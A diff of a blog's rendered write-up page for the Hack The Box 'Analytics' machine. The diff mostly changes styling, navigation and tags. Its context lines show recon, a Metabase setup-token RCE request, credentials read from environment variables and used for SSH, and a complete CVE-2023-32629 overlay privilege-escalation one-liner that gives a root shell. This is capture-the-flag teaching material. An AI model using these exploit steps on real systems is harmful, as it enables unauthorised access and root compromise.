@@ -1,6 +1,6 @@
 <!DOCTYPE html>
 <html class="dark" lang="en">
-<head><script src="/livereload.js?mindelay=10&amp;v=2&amp;port=1313&amp;path=livereload" data-no-instant defer></script>
+<head>
     <meta charset="utf-8"/>
     <meta content="width=device-width, initial-scale=1.0" name="viewport"/>
     <title>Analytics | figueron</title>
@@ -12,6 +12,7 @@
     <script src="https://cdn.tailwindcss.com?plugins=forms,container-queries,typography"></script>
     <link href="https://fonts.googleapis.com/css2?family=Space+Grotesk:wght@300;400;500;600;700&amp;display=swap" rel="stylesheet"/>
     <link href="https://fonts.googleapis.com/css2?family=Material+Symbols+Outlined:wght,FILL@100..700,0..1&amp;display=swap" rel="stylesheet"/>
+    <link href="/css/style.css" rel="stylesheet"/>
     
     <script>
         tailwind.config = {
@@ -73,8 +74,11 @@
                 <a class="text-sm font-medium transition-colors text-text-muted hover:text-white" 
                    href="/challenges/">/challenges</a>
 
-                <a class="text-sm font-medium transition-colors text-white border-b-2 border-white" 
+                <a class="text-sm font-medium transition-colors text-white border-b-2 border-white"
                    href="/machines/">/machines</a>
+
+                <a class="text-sm font-medium transition-colors text-text-muted hover:text-white"
+                   href="/posts/">/posts</a>
 
             </nav>
         </div>
@@ -150,7 +154,7 @@
 </ol>
 <h2 id="1-recon">1. Recon</h2>
 <p>As usual, we start with an Nmap scan to identify open ports and services.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>figueron@kali$ nmap -p- --min-rate <span style="color:#ae81ff">10000</span> 10.10.11.233
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>figueron@kali$ nmap -p- --min-rate <span style="color:#ae81ff">10000</span> 10.10.11.233
 </span></span><span style="display:flex;"><span>Starting Nmap 7.80 <span style="color:#f92672">(</span> https://nmap.org <span style="color:#f92672">)</span> at 2024-03-14 01:25 EDT
 </span></span><span style="display:flex;"><span>Nmap scan report <span style="color:#66d9ef">for</span> 10.10.11.233
 </span></span><span style="display:flex;"><span>Host is up <span style="color:#f92672">(</span>0.12s latency<span style="color:#f92672">)</span>.
@@ -194,11 +198,11 @@
 <li>To encode the payload in base64.</li>
 </ul>
 <p>We can get this by using the following command:</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>curl data.analytical.htb/api/session/properties -s | jq -r <span style="color:#e6db74">&#39;.&#34;setup-token&#34;&#39;</span>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>curl data.analytical.htb/api/session/properties -s | jq -r <span style="color:#e6db74">&#39;.&#34;setup-token&#34;&#39;</span>
 </span></span><span style="display:flex;"><span>249fa03d-fd94-4d5b-b94f-b4ebf3df681f
 </span></span></code></pre></div><p>This calls the Metabase API to get the setup token and then uses <code>jq</code> to extract the token from the JSON response.</p>
 <p>Now, with this token, we can make a POST request to the <code>/api/setup/validate</code> which will trigger the RCE, this is the request before our payload:</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>POST /api/setup/validate HTTP/1.1
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>POST /api/setup/validate HTTP/1.1
 </span></span><span style="display:flex;"><span>Host: localhost
 </span></span><span style="display:flex;"><span>Content-Type: application/json
 </span></span><span style="display:flex;"><span>Content-Length: <span style="color:#ae81ff">566</span>
@@ -226,7 +230,7 @@
 </span></span><span style="display:flex;"><span>    <span style="color:#f92672">}</span>
 </span></span><span style="display:flex;"><span><span style="color:#f92672">}</span>
 </span></span></code></pre></div><p>And this is the payload that we will use:</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>POST /api/setup/validate HTTP/1.1
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>POST /api/setup/validate HTTP/1.1
 </span></span><span style="display:flex;"><span>Host: localhost
 </span></span><span style="display:flex;"><span>Content-Type: application/json
 </span></span><span style="display:flex;"><span>Content-Length: <span style="color:#ae81ff">812</span>
@@ -257,7 +261,7 @@
 <h2 id="3-lateral-movement">3. Lateral Movement</h2>
 <p>After getting the rev shell, we land as <code>b7ed0bb2dd1e</code> but after looking for user flag, we only find a /home directory, of the user <code>metabase</code> which is empty.</p>
 <p>After looking a bit more, we can check environment variables and find 2 important things.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>SHELL<span style="color:#f92672">=</span>/bin/sh
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>SHELL<span style="color:#f92672">=</span>/bin/sh
 </span></span><span style="display:flex;"><span>MB_DB_PASS<span style="color:#f92672">=</span>
 </span></span><span style="display:flex;"><span>HOSTNAME<span style="color:#f92672">=</span>b7ed0bb2dd1e
 </span></span><span style="display:flex;"><span>LANGUAGE<span style="color:#f92672">=</span>en_US:en
@@ -288,7 +292,7 @@
 </span></span><span style="display:flex;"><span>OLDPWD<span style="color:#f92672">=</span>/
 </span></span></code></pre></div><p><code>META_USER=metalytics</code> and <code>META_PASS=An4lytics_ds20223#</code></p>
 <p>We can use this with sshpass to login as <code>metalytics</code> and get the user flag.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sshpass -p <span style="color:#e6db74">&#39;An4lytics_ds20223#&#39;</span> ssh metalytics@analytical.htb
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sshpass -p <span style="color:#e6db74">&#39;An4lytics_ds20223#&#39;</span> ssh metalytics@analytical.htb
 </span></span></code></pre></div><h2 id="4-privilege-escalation">4. Privilege Escalation</h2>
 <p>By runnning linpeas, we can see that this is a kernel version 6.2.0-25-generic, which is vulnerable to the <a href="https://github.com/g1vi/CVE-2023-2640-CVE-2023-32629">CVE-2023-32629</a></p>
 <p>
@@ -302,10 +306,10 @@ unshare -rm sh -c &ldquo;mkdir l u w m &amp;&amp; cp /u*/b*/p<em>3 l/;
 setcap cap_setuid+eip l/python3;mount -t overlay overlay -o rw,lowerdir=l,upperdir=u,workdir=w m &amp;&amp; touch m/</em>;&rdquo; &amp;&amp; u/python3 -c &lsquo;import os;os.setuid(0);os.system(&ldquo;id&rdquo;)&rsquo;</p>
 </blockquote>
 <p>This is the exploit:</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>unshare -rm sh -c <span style="color:#e6db74">&#34;mkdir l u w m &amp;&amp; cp /u*/b*/p*3 l/;
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>unshare -rm sh -c <span style="color:#e6db74">&#34;mkdir l u w m &amp;&amp; cp /u*/b*/p*3 l/;
 </span></span></span><span style="display:flex;"><span><span style="color:#e6db74">setcap cap_setuid+eip l/python3;mount -t overlay overlay -o rw,lowerdir=l,upperdir=u,workdir=w m &amp;&amp; touch m/*;&#34;</span> <span style="color:#f92672">&amp;&amp;</span> u/python3 -c <span style="color:#e6db74">&#39;import os;os.setuid(0);os.system(&#34;rm -rf l m u w; id&#34;)&#39;</span>
 </span></span></code></pre></div><p>And by changing the last command to <code>os.system(&quot;rm -rf l m u w; bash&quot;)</code> we can get a root shell.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>metalytics@analytics:~$ unshare -rm sh -c <span style="color:#e6db74">&#34;mkdir l u w m &amp;&amp; cp /u*/b*/p*3 l/;
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>metalytics@analytics:~$ unshare -rm sh -c <span style="color:#e6db74">&#34;mkdir l u w m &amp;&amp; cp /u*/b*/p*3 l/;
 </span></span></span><span style="display:flex;"><span><span style="color:#e6db74">setcap cap_setuid+eip l/python3;mount -t overlay overlay -o rw,lowerdir=l,upperdir=u,workdir=w m &amp;&amp; touch m/*;&#34;</span> <span style="color:#f92672">&amp;&amp;</span> u/python3 -c <span style="color:#e6db74">&#39;import os;os.setuid(0);os.system(&#34;rm -rf l m u w; bash&#34;)&#39;</span>
 </span></span><span style="display:flex;"><span>root@analytics:~#
 </span></span></code></pre></div><p>Now we can get the root flag.</p>
@@ -324,14 +328,14 @@ setcap cap_setuid+eip l/python3;mount -t overlay overlay -o rw,lowerdir=l,upperd
             <div class="flex flex-col gap-2">
                 <div class="flex justify-between text-[10px]">
                     <span class="text-text-muted">POSTS_PUBLISHED</span>
-                    <span class="text-white">25</span>
+                    <span class="text-white">26</span>
                 </div>
             </div>
             
             <div class="flex flex-col gap-3 p-3 bg-black rounded border border-border-subtle">
                 <span class="text-[10px] text-text-muted font-bold">LATEST_PWN</span>
-                <p class="text-xs text-white leading-relaxed line-clamp-2">Workshop</p>
-                <a class="text-[10px] text-white hover:underline font-bold" href="http://localhost:1313/challenges/web/workshop/">READ_LOG &gt;</a>
+                <p class="text-xs text-white leading-relaxed line-clamp-2">From 0 to 0.5 in Malware Development</p>
+                <a class="text-[10px] text-white hover:underline font-bold" href="https://figueron.site/posts/from-zero-to-malware/">READ_LOG &gt;</a>
             </div>
             
         </div>
@@ -436,10 +440,26 @@ setcap cap_setuid+eip l/python3;mount -t overlay overlay -o rw,lowerdir=l,upperd
                 <span class="text-text-muted group-hover:text-black/70">[6]</span>
             </a>
             
-            <a href="/tags/jwt" 
+            <a href="/tags/evasion" 
                class="px-2 py-1 border border-border-subtle bg-black text-primary text-[10px] rounded hover:bg-primary hover:text-black transition-all uppercase flex items-center gap-2 group">
                 
-                <span>#jwt</span>
+                <span>#evasion</span>
+                
+                <span class="text-text-muted group-hover:text-black/70">[1]</span>
+            </a>
+            
+            <a href="/tags/jku" 
+               class="px-2 py-1 border border-border-subtle bg-black text-primary text-[10px] rounded hover:bg-primary hover:text-black transition-all uppercase flex items-center gap-2 group">
+                
+                <span>#jku</span>
+                
+                <span class="text-text-muted group-hover:text-black/70">[1]</span>
+            </a>
+            
+            <a href="/tags/maldev" 
+               class="px-2 py-1 border border-border-subtle bg-black text-primary text-[10px] rounded hover:bg-primary hover:text-black transition-all uppercase flex items-center gap-2 group">
+                
+                <span>#maldev</span>
                 
                 <span class="text-text-muted group-hover:text-black/70">[1]</span>
             </a>
@@ -452,18 +472,18 @@ setcap cap_setuid+eip l/python3;mount -t overlay overlay -o rw,lowerdir=l,upperd
                 <span class="text-text-muted group-hover:text-black/70">[3]</span>
             </a>
             
-            <a href="/tags/php" 
-               class="px-2 py-1 border border-border-subtle bg-black text-primary text-[10px] rounded hover:bg-primary hover:text-black transition-all uppercase flex items-center gap-2 group">
-                
-                <span>#php</span>
-                
-                <span class="text-text-muted group-hover:text-black/70">[1]</span>
-            </a>
-            
             <a href="/tags/polkit" 
                class="px-2 py-1 border border-border-subtle bg-black text-primary text-[10px] rounded hover:bg-primary hover:text-black transition-all uppercase flex items-center gap-2 group">
                 
                 <span>#polkit</span>
+                
+                <span class="text-text-muted group-hover:text-black/70">[1]</span>
+            </a>
+            
+            <a href="/tags/process-injection" 
+               class="px-2 py-1 border border-border-subtle bg-black text-primary text-[10px] rounded hover:bg-primary hover:text-black transition-all uppercase flex items-center gap-2 group">
+                
+                <span>#process-injection</span>
                 
                 <span class="text-text-muted group-hover:text-black/70">[1]</span>
             </a>
@@ -484,10 +504,34 @@ setcap cap_setuid+eip l/python3;mount -t overlay overlay -o rw,lowerdir=l,upperd
                 <span class="text-text-muted group-hover:text-black/70">[6]</span>
             </a>
             
+            <a href="/tags/shellcode" 
+               class="px-2 py-1 border border-border-subtle bg-black text-primary text-[10px] rounded hover:bg-primary hover:text-black transition-all uppercase flex items-center gap-2 group">
+                
+                <span>#shellcode</span>
+                
+                <span class="text-text-muted group-hover:text-black/70">[1]</span>
+            </a>
+            
+            <a href="/tags/type-juggling" 
+               class="px-2 py-1 border border-border-subtle bg-black text-primary text-[10px] rounded hover:bg-primary hover:text-black transition-all uppercase flex items-center gap-2 group">
+                
+                <span>#type-juggling</span>
+                
+                <span class="text-text-muted group-hover:text-black/70">[1]</span>
+            </a>
+            
             <a href="/tags/web" 
                class="px-2 py-1 border border-border-subtle bg-black text-primary text-[10px] rounded hover:bg-primary hover:text-black transition-all uppercase flex items-center gap-2 group">
                 
                 <span>#web</span>
+                
+                <span class="text-text-muted group-hover:text-black/70">[1]</span>
+            </a>
+            
+            <a href="/tags/windows" 
+               class="px-2 py-1 border border-border-subtle bg-black text-primary text-[10px] rounded hover:bg-primary hover:text-black transition-all uppercase flex items-center gap-2 group">
+                
+                <span>#windows</span>
                 
                 <span class="text-text-muted group-hover:text-black/70">[1]</span>
             </a>
